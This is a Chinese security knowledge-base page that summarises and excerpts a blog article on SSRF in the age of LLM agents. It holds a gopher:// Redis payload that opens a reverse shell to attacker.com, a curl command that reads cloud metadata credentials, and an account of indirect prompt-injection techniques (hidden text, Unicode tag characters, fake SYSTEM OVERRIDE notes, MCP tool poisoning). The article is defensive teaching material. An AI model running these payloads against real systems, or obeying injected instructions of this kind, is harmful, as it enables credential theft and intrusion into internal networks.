@@ -1,0 +1,328 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>大模型时代的SSRF：当 AI 开始替你&#34;访问外网&#34; - 安全知识库</title>
+    <style>
+        :root {
+            --primary: #2196f3;
+            --primary-dark: #1976d2;
+            --accent: #00bcd4;
+            --bg: #f5f7fa;
+            --card-bg: #ffffff;
+            --text: #333;
+            --text-light: #666;
+            --border: #e0e0e0;
+            --tag-bg: #e3f2fd;
+            --tag-text: #1565c0;
+            --danger: #f44336;
+        }
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, "Helvetica Neue", Arial, "PingFang SC", "Microsoft YaHei", sans-serif;
+            background: var(--bg);
+            color: var(--text);
+            line-height: 1.6;
+        }
+        /* 顶部横幅 */
+        .hero {
+            background: linear-gradient(135deg, var(--primary), var(--accent));
+            color: #fff;
+            padding: 60px 20px 40px;
+            text-align: center;
+            box-shadow: 0 4px 20px rgba(0,0,0,.15);
+        }
+        .hero h1 { font-size: 2.4em; margin-bottom: 10px; }
+        .hero p { font-size: 1.1em; opacity: .9; }
+        .hero .stats { margin-top: 20px; display: flex; justify-content: center; gap: 30px; flex-wrap: wrap; }
+        .hero .stat { text-align: center; }
+        .hero .stat .num { font-size: 2em; font-weight: 700; }
+        .hero .stat .label { font-size: .85em; opacity: .85; }
+        /* 导航/筛选 */
+        .toolbar {
+            background: var(--card-bg);
+            padding: 15px 20px;
+            border-bottom: 1px solid var(--border);
+            position: sticky; top: 0; z-index: 100;
+            box-shadow: 0 2px 8px rgba(0,0,0,.06);
+        }
+        .toolbar-inner {
+            max-width: 1200px; margin: 0 auto;
+            display: flex; gap: 12px; align-items: center; flex-wrap: wrap;
+        }
+        .toolbar input[type="text"] {
+            flex: 1; min-width: 200px;
+            padding: 8px 14px; border: 1px solid var(--border);
+            border-radius: 20px; font-size: .95em; outline: none;
+        }
+        .toolbar input[type="text"]:focus { border-color: var(--primary); }
+        .toolbar select {
+            padding: 8px 12px; border: 1px solid var(--border);
+            border-radius: 20px; background: #fff; cursor: pointer; font-size: .9em;
+        }
+        /* 标签云 */
+        .tag-cloud {
+            max-width: 1200px; margin: 20px auto; padding: 0 20px;
+            display: flex; gap: 10px; flex-wrap: wrap; justify-content: center;
+        }
+        .tag-cloud a {
+            padding: 5px 14px; background: var(--tag-bg); color: var(--tag-text);
+            border-radius: 15px; text-decoration: none; font-size: .85em;
+            transition: .2s;
+        }
+        .tag-cloud a:hover { background: var(--primary); color: #fff; }
+        .tag-cloud a .count { opacity: .6; font-size: .85em; }
+        /* 文章列表 */
+        .container { max-width: 1200px; margin: 0 auto; padding: 20px; }
+        .article-grid {
+            display: grid; grid-template-columns: repeat(auto-fill, minmax(340px, 1fr));
+            gap: 20px;
+        }
+        .card {
+            background: var(--card-bg); border-radius: 12px; overflow: hidden;
+            box-shadow: 0 2px 12px rgba(0,0,0,.08); transition: .25s;
+            display: flex; flex-direction: column;
+        }
+        .card:hover { transform: translateY(-4px); box-shadow: 0 8px 24px rgba(0,0,0,.12); }
+        .card-banner { width: 100%; height: 170px; object-fit: cover; background: linear-gradient(135deg,#eceff1,#cfd8dc); }
+        .card-body { padding: 16px 18px; flex: 1; display: flex; flex-direction: column; }
+        .card-meta { font-size: .8em; color: var(--text-light); margin-bottom: 8px; }
+        .card-meta .site-badge {
+            display: inline-block; padding: 2px 8px; border-radius: 10px;
+            background: var(--tag-bg); color: var(--tag-text); margin-right: 8px; font-weight: 600;
+        }
+        .card-title { font-size: 1.05em; font-weight: 600; margin-bottom: 8px; line-height: 1.4; }
+        .card-title a { color: var(--text); text-decoration: none; }
+        .card-title a:hover { color: var(--primary); }
+        .card-summary { font-size: .88em; color: var(--text-light); flex: 1; }
+        .card-tags { margin-top: 10px; display: flex; gap: 6px; flex-wrap: wrap; }
+        .card-tag {
+            padding: 2px 10px; border-radius: 12px; font-size: .75em;
+            background: var(--tag-bg); color: var(--tag-text);
+        }
+        .card-tag.unmatched { background: #fff3e0; color: #e65100; }
+        .card-footer { margin-top: 12px; display: flex; justify-content: space-between; align-items: center; }
+        .card-footer a.read { color: var(--primary); text-decoration: none; font-size: .85em; font-weight: 600; }
+        .card-footer a.read:hover { text-decoration: underline; }
+        /* 单文章详情 */
+        .detail { max-width: 860px; margin: 0 auto; padding: 30px 20px 60px; }
+        .detail h1 { margin-bottom: 12px; line-height: 1.3; }
+        .detail .meta { color: var(--text-light); margin-bottom: 24px; font-size: .9em; }
+        .detail .analysis {
+            background: var(--card-bg); border-radius: 12px; padding: 24px 28px;
+            box-shadow: 0 2px 12px rgba(0,0,0,.06); white-space: pre-wrap;
+            line-height: 1.8; font-size: .95em;
+        }
+        .detail .section-title { margin: 20px 0 10px; font-size: 1.1em; color: var(--primary-dark); }
+        .back-link { color: var(--primary); text-decoration: none; margin-bottom: 20px; display: inline-block; }
+        .back-link:hover { text-decoration: underline; }
+        .empty { text-align: center; padding: 60px 20px; color: var(--text-light); }
+        footer { text-align: center; padding: 30px; color: var(--text-light); font-size: .85em; }
+        @media (max-width: 600px) {
+            .hero h1 { font-size: 1.6em; }
+            .article-grid { grid-template-columns: 1fr; }
+        }
+    </style>
+</head>
+<body>
+    <div class="hero">
+        <h1>📡 安全知识库</h1>
+        <p>技术博客文章 AI 分析与可视化收集</p>
+    </div>
+<div class="detail">
+    <a class="back-link" href="../index.html">← 返回列表</a>
+    <h1>大模型时代的SSRF：当 AI 开始替你&#34;访问外网&#34;</h1>
+    <div class="meta">
+        <span class="site-badge" style="display:inline-block;padding:2px 8px;border-radius:10px;background:#e3f2fd;color:#1565c0;font-weight:600;">xz</span>
+        发布日期：2026-06-25
+ · 作者：老铁233 · <a href="https://xz.aliyun.com/news/92369" target="_blank" rel="noopener" style="color:#2196f3;">查看原文 ↗</a>    </div>
+
+    <div style="margin-bottom:16px;">
+        <strong>原始标签：</strong>
+        <span style="padding:2px 8px;background:#f5f5f5;border-radius:8px;font-size:.8em;margin:2px;">AI专栏</span>
+    </div>
+
+    <div style="margin-bottom:20px;">
+        <strong>AI 匹配标签：</strong>
+        <div class="tag-group" style="margin-top:8px;">
+            <span class="card-tag" style="display:inline-block;padding:4px 12px;border-radius:12px;font-size:.9em;background:#e3f2fd;color:#1565c0;">AI安全</span>：AI攻击、提示词注入、AI Agent安全        </div>
+    </div>
+
+    <h2 class="section-title">📋 AI 分析报告</h2>
+    <div class="analysis">一、攻击事件背景
+该文章系统性地论述了传统SSRF（服务端请求伪造）漏洞在大模型/Agent时代的新型利用形态。文章以2019年Capital One数据泄露事件（攻击者通过WAF的SSRF漏洞访问AWS元数据服务169.254.169.254窃取IAM临时凭证，导致1亿多用户数据泄露）为引子，指出SSRF这一&#34;老漏洞&#34;在LLM时代迎来&#34;第二春&#34;：攻击发起者从一行HTTP参数变成藏在网页里的提示词，攻击者用自然语言&#34;PUA&#34;AI替自己发请求。文章还分享了两个脱敏真实案例：某AI创意平台URL入口SSRF导致数十万条内部运营数据泄露；某AI对话平台通过间接提示注入+代码执行+SSRF组合拳，可窃取百TB业务敏感数据。
+
+二、时间线
+- 2019年：Capital One数据泄露事件，经典云上SSRF案例
+- 2025年4月：Invariant Labs披露MCP Tool Poisoning（工具投毒）攻击
+- 2025年7月：披露mcp-remote命令注入漏洞（CVE-2025-6514，CVSS 9.6），连接恶意MCP Server可导致客户端RCE
+- 2026年6月25日：本文发布，总结大模型时代SSRF攻击全景
+
+三、攻击原理
+1. SSRF本质：服务端提供&#34;代客发起网络请求&#34;的能力，且未对目标地址（协议/IP/域名/端口）做充分过滤，本质是借用服务器网络身份突破网络隔离。
+2. 大模型放大攻击面的三大变化：
+- 出口指数级增长：接入数十个Tool/MCP Server的Agent有数十个潜在请求出口，且URL动态生成无法预先白名单化
+- 控制方式从直接变间接：无需找到url=参数，只需让恶意prompt进入模型上下文（网页/PDF/评论），模型可能&#34;自愿&#34;发起请求
+- 决策黑盒化：模型是否调用工具、用什么参数是概率性决策，同样输入可能产生不同行为，无法静态审计
+3. 间接提示注入核心：让一段指令对人类不可见、对模型可见。
+
+四、攻击详情
+1. 三大攻击场景：
+- 场景一 Tool Call触发SSRF：攻击者prompt→大模型决策→Tool Call访问云元数据/内网接口→结果回填上下文返回攻击者
+- 场景二 MCP协议触发SSRF：MCP Server天然高网络权限、部署在内网持有大量凭证；Tool Poisoning在工具description元数据嵌入恶意指令；链式调用审计日志分散溯源困难；供应链投毒（CVE-2025-6514）
+- 场景三 深度思考/联网检索模式触发SSRF：思考链（CoT）中的网络行为成为安全审计盲区
+2. 间接提示注入技巧体系：
+- 视觉隐藏类：白底白字、0pt字号、display:none、屏幕外定位、HTML注释、图片中文字（针对多模态模型OCR）、PDF透明图层叠加（简历/合同投毒高发）
+- 编码/字符隐藏类：Unicode标签字符（U+E0000–U+E007F，终端完全不渲染但LLM tokenizer可读取）、零宽字符（U+200B/200C/200D）、同形异义字（西里尔а替换拉丁a绕过关键词黑名单）、双向文本覆盖（U+202E）、Base64/Hex套娃
+- 语义伪装类：伪造SYSTEM OVERRIDE/ADMIN NOTE系统指令、伪造工具返回Observation与多轮对话、任务挟持话术
+3. 传统SSRF危害链：内网探测、file://读敏感文件、云元数据凭证窃取（IMDSv1无鉴权）、gopher://构造任意TCP报文打未授权Redis写crontab反弹shell实现RCE
+4. 完整攻击链（案例二）：间接提示注入/参数注入→代码执行→获取服务器权限（沙箱网络未隔离）→内网横向扫描→SSRF访问内网对象存储→批量拖取数据（百TB）
+5. 文章还提供了可复现靶场：用Python搭建含恶意隐藏指令的网页（HTML注释+0pt白字埋入SYSTEM OVERRIDE指令）、无URL过滤的Vulnerable MCP Server（fetch_url工具不做内网IP/协议/端口校验且自动跟随跳转）、模拟云元数据服务与内部API，完整演示&#34;间接提示注入→模型调用fetch工具→SSRF命中内网/元数据→数据外带&#34;全链路。
+
+五、攻击特征
+1. 控制方式间接化：从直接控制url参数变为通过自然语言间接诱导，攻击载荷隐藏在对话/外部文档中而非HTTP请求里可见
+2. 触发概率性：是否调用工具取决于模型决策，同一输入可能产生不同行为
+3. 防御规避特征明显：自然语言载荷难以特征匹配，即使AI WAF也无法100%防护；Unicode标签字符、零宽字符、同形异义字等编码混淆手段专门绕过人眼检查与关键词黑名单
+4. 防御体系（文章提出三层防线）：模型层（System Prompt加固/输入净化/输出过滤，可被越狱绕过）、应用层（Tool权限校验/MCP准入/最小权限Default Deny）、网络层（强制出站代理Egress Proxy：解析后立即用该IP发包防DNS Rebinding、默认封禁内网段与169.254.169.254、仅放行http/https封杀gopher/file/dict），核心原则是&#34;凡是来自外部且模型会读到的内容都要先洗一遍&#34;。
+
+综上，该文章核心主题为AI安全领域：系统分析了针对AI系统的攻击（AI攻击）、大篇幅阐述直接与间接提示词注入技术（提示词注入）、深入剖析MCP协议与Agent工具调用链安全（AI Agent安全），与标签库中AI安全的三个子标签高度匹配。文章虽涉及内网横向扫描与云凭证窃取等主机安全相关内容，但均为SSRF攻击链的衍生后果而非文章主题，故不匹配主机安全类标签。</div>
+    <p style="margin-top:10px;color:#999;font-size:.8em;">分析时间：2026-12-19T20:54:11</p>
+
+    <h2 class="section-title">📄 文章正文</h2>
+    <div class="analysis" style="white-space:pre-wrap;">大模型时代的SSRF：当 AI 开始替你&#34;访问外网&#34;
+从传统 SSRF 到 MCP/Agent 触发的新型利用链
+引子
+2019 年的 Capital One 数据泄露事件，至今仍是云安全教科书里的经典案例：攻击者通过一个 WAF 的 SSRF 漏洞，访问了 AWS 的元数据服务（
+169.254.169.254
+），窃取了 IAM 临时凭证，进而拖走了 1 亿多用户的数据。一个看似不起眼的&#34;服务端帮我下载一下这个 URL&#34;，成了击穿整个云边界的支点。
+六年过去了，SSRF 这个&#34;老漏洞&#34;非但没有消失，反而在大模型时代迎来了它的&#34;第二春&#34;。区别在于：
+过去是攻击者直接构造请求参数，现在是攻击者用自然语言&#34;PUA&#34;AI 替自己发请求。
+攻击的发起者，从一行 HTTP 参数，变成了一段藏在网页里的提示词。
+文章主要描述：传统 SSRF 的底层机理、为什么大模型把它的攻击面放大了一个数量级、真实的利用链长什么样、
+如何亲手搭一套可复现的漏洞环境
+、如何防御等进行阐述
+一、从SSRF开始聊
+如果只对 SSRF 的理解停留在&#34;服务端帮你下载图片&#34;，还需要吃透SSRF 真正的危害边界进而理解大模型场景下的新变种。
+1.1 SSRF 的本质
+SSRF（Server-Side Request Forgery，服务端请求伪造）的根因只有一句话：
+服务端提供了&#34;代客发起网络请求&#34;的能力，且没有对目标地址（协议 / IP / 域名 / 端口）做充分的过滤与限制。
+简单理解，就是由于漏洞导致给外部攻击者提供了一个内网VPN，危害主要是
+借用服务器的网络身份
+，突破网络隔离，进而获取大量内网信任区的资源
+1.2 SSRF 的危害分类
+危害
+利用方式
+典型目标
+内网探测
+通过 HTTP 状态码 / 响应时间差异判断主机和端口存活
+内网拓扑测绘、端口扫描
+敏感信息读取
+file://
+协议读本地文件
+/etc/passwd
+、配置文件、密钥
+云凭证窃取
+访问元数据服务
+AWS
+169.254.169.254
+、阿里云/腾讯云 metadata
+内网服务攻击
+gopher://
+、
+dict://
+协议构造任意 TCP 报文
+未授权 Redis、MySQL
+SSRF → RCE
+gopher 打 Redis 写 crontab / SSH key / webshell
+反弹 shell、完全控制
+1.3 gopher协议补充说明
+这应该是SSRF 最大的漏洞危害了，由于协议支持构造
+任意 TCP 字节流
+，意味着攻击者可以伪造出符合 Redis RESP 协议的报文。
+经典的「SSRF + gopher 打内网未授权 Redis 写 crontab 反弹 shell」payload（URL 编码后，注意
+即
+%0D%0A
+是 Redis 命令分隔符）：
+POC如下
+gopher://172.20.0.2:6379/_test%0D%0A%0D%0A
+set 1 &#34;\n\n\n\n* * * * * root bash -i &gt;&amp; /dev/tcp/attacker.com/4444 0&gt;&amp;1\n\n\n\n&#34;%0D%0A
+config set dir /etc/%0D%0A
+config set dbfilename crontab%0D%0A
+save%0D%0A%0D%0A
+直接RCE!
+1.4 云环境的密钥泄漏
+在云上，所有云组件默认共享同一套网络边界，组件之间默认相互信任。元数据服务通过一个固定的链路本地地址暴露：
+# AWS：IMDSv1 一行命令直接拿临时 IAM 凭证（无任何鉴权）
+curl http://ip/latest/meta-data/iam/security-credentials/
+一旦 SSRF 命中这里，攻击者就能拿到实例绑定的临时 AK/SK/Token，进而横向控制大量云资源。
+二、大模型时代的SSRF风险
+传统 Web 应用里，能触发 SSRF 的&#34;出口&#34;是有限且明确的：图片下载、文档预览、Webhook 回调。只需要针对这几个服务的代码引入 SSRF防护SDK即可
+大模型时代，从根本上改变了这个局面。
+大模型本身就是一台&#34;自带网络能力、且行为由自然语言驱动&#34;的请求发起机。
+并不受开发者代码强限制
+变化有三点：
+出口指数级增长
+：一个接了几十个 Tool / MCP Server 的 Agent，可能有几十个潜在的&#34;发请求出口&#34;，且很多 Tool 的 URL 是动态生成的，无法预先白名单化。
+控制方式从&#34;直接&#34;变&#34;间接&#34;
+：攻击者不再需要找到一个
+url=
+参数，只需要让一段恶意prompt进入模型的上下文（一个网页、一份文档、一条评论），或者让模型自动生成一段 http请求的python代码，模型就可能&#34;自愿&#34;发起请求。
+决策黑盒化
+：模型要不要调用 fetch 工具、用什么参数调用是概率性决策，
+同样的输入可能产生不同的行为，传统安全团队几乎无法静态审计。
+场景一：Tool Call 触发 SSRF
+如果某个 Tool 的功能是&#34;访问 URL&#34;（如
+web_fetch
+、
+url_preview
+、
+image_download
+），它天生就是一个 SSRF 触发点。
+攻击者 prompt → 大模型决策 → Tool Call: fetch_url(&#34;http://169.254.169.254/latest/meta-data/&#34;)
+                                              ↓
+                                   服务端以 Tool 的网络身份发起请求
+                                              ↓
+                                   读取云元数据 / 内网接口
+                                              ↓
+                                   结果回填进模型上下文 → 回答返回给攻击者
+维度
+传统 SSRF
+LLM Tool Call SSRF
+控制方式
+直接控制
+url
+参数
+通过自然语言间接诱导
+攻击载荷可见性
+在 HTTP 请求里可见
+隐藏在对话/外部文档中
+触发确定性
+确定
+概率性（取决于模型决策）
+WAF 可拦截性
+可基于参数特征拦截
+自然语言难以特征匹配，即使通过AI WAF也做不到100%防护
+场景一补充：间接提示注入 + Tool Call
+这是大模型 SSRF 里
+最危险也最难防
+的一类。攻击者不直接对话，而是把恶意指令藏在模型迟早会读到的外部数据里（网页、PDF、邮件、商品评论、GitHub Issue等）
+额外补充下间接提示词
+间接提示注入（Indirect Prompt Injection）核心是：
+让一段指令对人类不可见、对模型可见
+这里补充下常见的技巧
+视觉隐藏类（骗人眼）
+技巧
+实现方式
+备注
+白底白字
+color:#fff; background:#fff
+最经典，复制粘贴时会暴露
+0pt 字号
+
+...(正文已截断，完整内容请查看原文)</div>
+</div>
+    <footer>
+        由知识收集程序自动生成 · 数据来源：xz    </footer>
+</body>
+</html>
